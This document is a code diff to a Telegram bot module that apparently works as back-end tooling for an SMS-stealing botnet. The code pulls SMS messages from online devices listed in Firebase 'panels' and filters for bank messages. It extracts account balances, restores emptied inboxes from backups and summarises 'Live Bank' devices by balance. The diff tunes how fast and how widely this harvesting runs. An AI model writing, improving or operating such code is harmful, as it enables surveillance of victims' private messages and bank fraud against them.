@@ -1,18 +1,22 @@
 import { Markup } from 'telegraf';
 import { fetchPanelDevices, normalizeFirebaseUrl } from './panelCore.mjs';
-import { mapPool } from './pool.mjs';
+import { mapPoolWithTimeout } from './pool.mjs';
 import {
   processBankMessages,
   formatSmsWhen,
   maxMoneyInText,
 } from './bankSms.mjs';
-import { tryRestoreInboxFromBackup } from './messageRestore.mjs';
+import { tryRestoreInboxIfEmpty } from './messageRestore.mjs';
 
-const restoreAttempted = new Set();
-
-const DEFAULT_PANEL_PARALLEL = 64;
-const DEVICE_BATCH = 12;
-const SMS_LIMIT = 2000;
+const DEFAULT_PANEL_PARALLEL = 32;
+const DEVICE_BATCH = 6;
+const SMS_LIMIT = 700;
+const MAX_ONLINE_PER_PANEL = Math.max(
+  3,
+  Math.min(30, parseInt(process.env.BANKCONNECT_MAX_ONLINE_PER_PANEL || '10', 10) || 10)
+);
+const PANEL_ITEM_MS = Math.max(15_000, parseInt(process.env.BANKCONNECT_PANEL_MS || '35000', 10) || 35_000);
+const RESTORE_EMPTY_INBOX = process.env.BANKCONNECT_RESTORE !== '0';
 const DAYS = 30;
 
 const BANK_RULES = [
@@ -75,7 +79,7 @@ async function fetchDeviceMessages(device, limit = SMS_LIMIT) {
   const base = normalizeFirebaseUrl(device.panelUrl);
   const path = `${base}/messages/${encodeURIComponent(device.id)}.json`;
   const authKey = device.panelKey?.trim();
-  const timeoutMs = 9000;
+  const timeoutMs = 5500;
 
   const getJson = async url => {
     const ctrl = new AbortController();
@@ -114,24 +118,24 @@ function balanceFromSms(m) {
   return bal;
 }
 
-function pickConnection(device, restoreStats) {
-  return async () => {
-    const rk = `${device.panelUrl}|${device.id}`;
-    if (!restoreAttempted.has(rk)) {
-      restoreAttempted.add(rk);
+async function scanDeviceForConnection(device, restoreStats) {
+  let data = await fetchDeviceMessages(device);
+  let { bankSms } = processBankMessages(data, DAYS);
+  if (!bankSms.length && RESTORE_EMPTY_INBOX) {
+    const keyN = data && typeof data === 'object' ? Object.keys(data).length : 0;
+    if (keyN <= 8) {
       const panel = { url: device.panelUrl, key: device.panelKey || '' };
-      const r = await tryRestoreInboxFromBackup(panel, device.id);
+      const r = await tryRestoreInboxIfEmpty(panel, device.id, data);
       if (r.restored > 0) {
         restoreStats.restored += r.restored;
         restoreStats.devices++;
-      } else if (r.ok === false && r.backupCount > 0 && r.goodCount === 0) {
-        restoreStats.miss++;
+        data = await fetchDeviceMessages(device);
+        bankSms = processBankMessages(data, DAYS).bankSms;
       }
     }
-    const data = await fetchDeviceMessages(device);
-    const { bankSms } = processBankMessages(data, DAYS);
-    let best = null;
-    for (const m of bankSms) {
+  }
+  let best = null;
+  for (const m of bankSms) {
       const bank = detectBankLabel(m.sender, m.text) || senderShortcut(m.sender);
       let balance = balanceFromSms(m);
       if (balance <= 0) balance = maxMoneyInText(m.text);
@@ -153,8 +157,7 @@ function pickConnection(device, restoreStats) {
         };
       }
     }
-    return best;
-  };
+  return best;
 }
 
 function bucketBalance(bal) {
@@ -180,27 +183,32 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
     20,
     Math.min(80, opts.panelParallel ?? DEFAULT_PANEL_PARALLEL)
   );
-  restoreAttempted.clear();
   const t0 = Date.now();
   const connections = [];
   let onlineTotal = 0;
+  let onlineSmsScanned = 0;
   let panelsDone = 0;
   const panelsWithBank = new Set();
   const restoreStats = { restored: 0, devices: 0, miss: 0 };
 
-  await mapPool(panels, panelParallel, async panel => {
+  const { timedOut } = await mapPoolWithTimeout(
+    panels,
+    panelParallel,
+    async panel => {
     let devices = [];
     try {
       devices = await fetchPanelDevices(panel);
     } catch {
       devices = [];
     }
-    const online = devices.filter(d => d.status);
-    onlineTotal += online.length;
+    const allOnline = devices.filter(d => d.status);
+    onlineTotal += allOnline.length;
+    const online = allOnline.slice(0, MAX_ONLINE_PER_PANEL);
+    onlineSmsScanned += online.length;
 
     for (let i = 0; i < online.length; i += DEVICE_BATCH) {
       const chunk = online.slice(i, i + DEVICE_BATCH);
-      const rows = await Promise.all(chunk.map(d => pickConnection(d, restoreStats)()));
+      const rows = await Promise.all(chunk.map(d => scanDeviceForConnection(d, restoreStats)));
       for (const r of rows) {
         if (!r) continue;
         connections.push(r);
@@ -209,7 +217,7 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
     }
 
     panelsDone++;
-    if (panelsDone % 30 === 0 || panelsDone === panels.length) {
+    if (panelsDone % 15 === 0 || panelsDone === panels.length) {
       onProgress?.({
         panelsDone,
         panelsTotal: panels.length,
@@ -218,7 +226,9 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
         smsRestored: restoreStats.restored,
       });
     }
-  });
+    },
+    PANEL_ITEM_MS
+  );
 
   const byBank = new Map();
   const buckets = {
@@ -246,6 +256,9 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
     byBank,
     stats: {
       onlineTotal,
+      onlineSmsScanned,
+      maxOnlinePerPanel: MAX_ONLINE_PER_PANEL,
+      panelsTimedOut: timedOut,
       panelsTotal: panels.length,
       panelsWithBank: panelsWithBank.size,
       connectionCount: connections.length,
@@ -267,6 +280,7 @@ export function buildConnectionsSummary(scan, sourceLabel = 'Panel list') {
     '━━━━━━━━━━━━━━━━━━━━',
     '',
     `🟢 TOTAL ONLINE DEVICES: ${s.onlineTotal.toLocaleString('en-IN')}`,
+    `   (SMS scan: ${(s.onlineSmsScanned ?? s.onlineTotal).toLocaleString('en-IN')} · max ${s.maxOnlinePerPanel ?? 10}/panel)`,
     `📄 Source: ${sourceLabel}`,
     '',
     `🌐 Total FBs: ${s.panelsTotal} | Live Bank FBs: ${s.panelsWithBank}`,
